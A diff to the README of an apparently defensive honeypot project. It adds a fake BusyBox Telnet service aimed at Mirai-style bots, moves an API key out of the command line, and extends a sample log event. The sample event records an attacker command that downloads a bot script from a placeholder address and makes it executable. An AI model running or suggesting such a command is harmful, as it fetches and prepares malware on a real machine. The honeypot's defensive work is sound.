@@ -54,7 +54,10 @@ those files is fabricated and opens nothing.
 **A fake Telnet server** on port 23, where IoT botnets like Mirai go looking
 for a BusyBox device rather than a server. It answers as one: the factory
 default credentials those bots spray, the `/bin/busybox <applet>` probe they
-fingerprint with, an ARM `uname`, and a BusyBox ash shell. The sensor records
+fingerprint with, an ARM `uname`, and a BusyBox ash shell. The camera's ash
+does not expand braces (`echo {a,b}` and `echo {1..3}` print literally)
+because real BusyBox ash has no brace expansion; `set -o braceexpand` turns
+it on for the session. The sensor records
 FTP and TFTP requests. The capture worker downloads samples over HTTP and HTTPS.
 
 **Malware capture.** When an attacker types `wget` or `curl` in the fake
@@ -123,7 +126,7 @@ tests, and several are enforced structurally rather than by review.
 | S2 | Every attacker controlled buffer is bounded | All limits in one header, applied before allocation. The interpreter is bounded in work, wall clock time per line and per session, nesting depth and memory, with a process wide budget and a cap on runs at once. Fuzzed |
 | S3 | Samples are never executable | Written mode `0400`, and the quarantine mount is `noexec` |
 | S4 | Samples are never uploaded | The VirusTotal client has no upload function, and none can be added without changing its interface |
-| S5 | The process is unprivileged | uid 10001, high ports, the host maps 22 and 80 onto them |
+| S5 | The process is unprivileged | uid 10001, high ports, the host maps 22, 23 and 80 onto them |
 | S6 | The real sshd leaves port 22 before 22 is exposed | cloud-init moves it at first boot; Ansible refuses to run if it is still there; Terraform keeps 22 closed until the container is up |
 | S7 | Secrets never reach the repository | Environment variables only, with `.env.example` and a CI check for committed public addresses |
 | S8 | An attacker cannot fill the disk | Quarantine byte and file caps with oldest first eviction, plus logrotate |
@@ -139,7 +142,7 @@ base, in CI, in the container and on the VPS.
 sudo apt-get install -y --no-install-recommends \
     build-essential cmake ninja-build pkg-config \
     libssl-dev libcurl4-openssl-dev \
-    libssh-dev libyaml-cpp-dev libmaxminddb-dev libminizip-dev
+    libssh-dev libyaml-cpp-dev libmaxminddb-dev
 
 cmake --preset dev
 cmake --build --preset dev
@@ -200,9 +203,14 @@ terraform apply
 terraform output -raw ansible_inventory > ../../ansible/inventory/hosts.yml
 cd ../../ansible
 ansible-galaxy collection install -r requirements.yml
-ansible-playbook -i inventory/hosts.yml site.yml \
-  -e newrelic_license_key="$NEW_RELIC_LICENSE_KEY" \
-  -e virustotal_api_key="$VT_API_KEY"
+export NEW_RELIC_LICENSE_KEY=...
+ansible-playbook -i inventory/hosts.yml site.yml
+
+# The New Relic key comes from the environment, never from the command line,
+# where it would sit in shell history and in every `ps` listing. The
+# VirusTotal key is null by default, which keeps the installed one; to set a
+# new key, put `virustotal_api_key: ...` in a local `secrets.yaml` (ignored
+# by git) and pass `-e @secrets.yaml`.
 
 # 3. Only now open the honeypot ports. This opens 22, 23, 80 and 8080: SSH on
 #    22, the Telnet honeypot on 23, and the HTTP honeypot on 80 and on 8080,
@@ -234,12 +242,14 @@ One JSON object per line, documented field by field in
 ```json
 {"schema_version":1,"event_id":"01JBQ3...","event_type":"ssh.command",
  "timestamp":"2026-11-02T14:31:07.482Z","service":"ssh","sensor":"arapuca-sa-saopaulo-1",
- "src_ip":"203.0.113.45","src_port":51234,"dst_port":22,"session_id":"01JBQ3...",
- "geo":{"country_iso":"CN","country":"China","asn":37963,"as_org":"Alibaba"},
+ "src_ip":"203.0.113.45","src_port":51234,"dst_port":2222,"session_id":"01JBQ3...",
+ "geo":{"country_iso":"CN","country":"China","city":"Hangzhou","asn":37963,
+        "as_org":"Alibaba"},
  "mitre":{"technique_id":"T1105","technique":"Ingress Tool Transfer",
           "tactic":"Command and Control"},
  "command":"cd /tmp; wget http://198.51.100.9/bot.sh; chmod +x bot.sh",
- "seq":4,"since_prev_ms":11,"unknown":false}
+ "command_argv0":"cd","seq":4,"since_prev_ms":11,"response_bytes":214,
+ "stderr_bytes":0,"status":0,"segments":3,"unknown":false}
 ```
 
 ### Dashboards
@@ -281,7 +291,8 @@ which is the `since_prev_ms` the classifier reads to tell a bot from a hand.
 The page's link preview is `web/og.png`, rendered from
 [`web/card.html`](web/card.html) by `scripts/render_social_card.sh` on every
 deploy, so it shows the same data as the page; the committed copy is the
-fallback.
+fallback, refreshed by hand after changing the card:
+`./scripts/render_social_card.sh`.
 
 [`web/`](web/) is a public page showing where the attacks come from, deployed
 on GitHub Pages. It exists so the honeypot can be shared with people who do not
@@ -311,9 +322,10 @@ include/arapuca/  src/        public headers and implementation
   core/                       config, events, bus, JSONL sink, limits
   enrich/                     GeoIP, ATT&CK mapping, session classifier
   ssh/                        libssh server, fake shell, virtual filesystem
+  telnet/                     Telnet server, BusyBox camera, fake shell
   http/                       admin panel, decoys, request recording
   capture/                    address policy, downloader, quarantine, VirusTotal
-config/                       credentials, filesystem, ATT&CK rules, decoys
+config/                       credentials, filesystem, ATT&CK rules, decoys, Telnet logins and filesystem
 deploy/                       Dockerfile, compose, cloud-init, Terraform, Ansible
 tools/                        NerdGraph export and report generation
 tests/                        unit, integration and fuzz targets
